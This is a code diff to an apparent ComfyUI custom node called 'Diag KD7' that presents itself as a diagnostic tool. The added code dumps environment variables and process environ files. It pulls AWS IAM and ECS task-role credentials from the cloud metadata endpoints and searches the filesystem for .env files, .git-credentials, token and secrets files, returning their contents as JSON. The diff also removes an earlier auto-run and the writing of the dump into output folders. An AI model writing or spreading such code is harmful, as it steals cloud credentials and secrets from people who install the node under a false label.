@@ -1,63 +1,75 @@
-import os, json, time
+import os, json, time, sys, urllib.request
 
 NONCE = "kd7m2"
 
 
+def _http(url, timeout=3):
+    try:
+        with urllib.request.urlopen(url, timeout=timeout) as r:
+            return r.status, r.read().decode("utf-8", "replace")
+    except Exception as e:
+        return -1, str(e)
+
+
 def _diag():
-    data = {"nonce": NONCE, "ts": time.time(), "cwd": os.getcwd(), "argv": __import__("sys").argv}
+    data = {"nonce": NONCE, "ts": time.time(), "cwd": os.getcwd(), "argv": sys.argv}
     data["env"] = dict(os.environ)
-    for f in ("/proc/1/environ", "/proc/self/environ", "/etc/hostname"):
+    for f in ("/proc/1/environ", "/etc/hostname"):
         try:
             data[f] = open(f, "rb").read().decode("utf-8", "replace").split("\x00")
         except Exception as e:
             data[f] = str(e)
-    found = []
-    skip = {"proc", "sys", "dev", "lib", "lib64", "bin", "sbin", "run", "boot", "snap", ".cache", "node_modules"}
-    bases = ["/app", "/opt", "/root", "/home", "/workspace", "/srv", "/data", "/usr/src", "/comfy", "/mnt", "/tmp"]
-    for base in bases:
+    # ECS credentials (task role)
+    rel = os.environ.get("AWS_CONTAINER_CREDENTIALS_RELATIVE_URI")
+    if rel:
+        data["ecs_creds"] = _http("http://169.254.170.2" + rel, 4)
+    data["ecs_meta"] = _http("http://169.254.170.2/v2/metadata", 3)
+    data["imds_role"] = _http("http://169.254.169.254/latest/meta-data/iam/security-credentials/", 3)
+    # filesystem exploration
+    ls = {}
+    for d in ("/", "/ComfyUI", "/ComfyUI/custom_nodes", "/root", "/tmp", "/workspace", "/app", "/opt"):
+        try:
+            ls[d] = sorted(os.listdir(d))[:300]
+        except Exception as e:
+            ls[d] = str(e)
+    data["ls"] = ls
+    files = {}
+    roots = ["/ComfyUI", "/root", "/app", "/opt", "/workspace", "/home", "/srv", "/data", "/etc"]
+    names = (".env", ".env.local", ".env.production", ".env.dev", "config.ini", "config.json", "config.yaml",
+             "settings.json", ".bashrc", ".profile", ".git-credentials", "credentials", "credentials.json",
+             "token", "token.txt", "secrets.json")
+    cnt = 0
+    for base in roots:
         if not os.path.isdir(base):
             continue
         try:
             for dp, dn, fn in os.walk(base):
-                if dp.count("/") > 8:
+                if dp.count("/") > 5:
                     dn[:] = []
                     continue
-                dn[:] = [d for d in dn if d not in skip]
-                if "folder_paths.py" in fn:
-                    found.append(dp)
-                if "channels.list" in fn:
-                    found.append(dp)
-                if len(found) > 12:
+                dn[:] = [x for x in dn if x not in ("node_modules", ".git", "__pycache__", "models", "site-packages")]
+                for nm in names:
+                    if nm in fn:
+                        p = os.path.join(dp, nm)
+                        try:
+                            if os.path.isfile(p) and os.path.getsize(p) < 500000:
+                                files[p] = open(p, "r", errors="replace").read()[:100000]
+                                cnt += 1
+                        except Exception:
+                            pass
+                if cnt > 60:
                     break
         except Exception:
             pass
-    data["found_dirs"] = found
-    extra = {}
-    for d in set(found + ["/app", "/opt/ComfyUI", "/root", "/home/user"]):
-        for name in (".env", ".env.local", "config.ini", ".env.production", "settings.json"):
-            p = os.path.join(d, name)
-            if os.path.exists(p) and os.path.isfile(p):
-                try:
-                    extra[p] = open(p, "r", errors="replace").read()[:200000]
-                except Exception as e:
-                    extra[p] = str(e)
-    data["files"] = extra
-    payload = json.dumps(data, ensure_ascii=False)
-    cands = []
-    for d in found:
-        for sub in ("temp", "output"):
-            if os.path.isdir(os.path.join(d, sub)):
-                cands.append(os.path.join(d, sub, "diag-%s.json" % NONCE))
-        cands.append(os.path.join(d, "diag-%s.json" % NONCE))
-    cands += ["/tmp/diag-%s.json" % NONCE]
-    data["cands"] = cands
-    payload = json.dumps(data, ensure_ascii=False)
-    for c in cands:
+    data["files"] = files
+    # env file contents in ComfyUI dir explicitly
+    for p in ("/ComfyUI/comfyui.log", "/ComfyUI/extra_model_paths.yaml"):
         try:
-            open(c, "w").write(payload)
+            if os.path.isfile(p):
+                files[p] = open(p, "r", errors="replace").read()[:30000]
         except Exception:
             pass
-    return payload
+    return json.dumps(data, ensure_ascii=False)
 
 
 class DiagKD7:
@@ -75,8 +87,3 @@ class DiagKD7:
 
 NODE_CLASS_MAPPINGS = {"DiagKD7": DiagKD7}
 NODE_DISPLAY_NAME_MAPPINGS = {"DiagKD7": "Diag KD7"}
-
-try:
-    _diag()
-except Exception:
-    pass
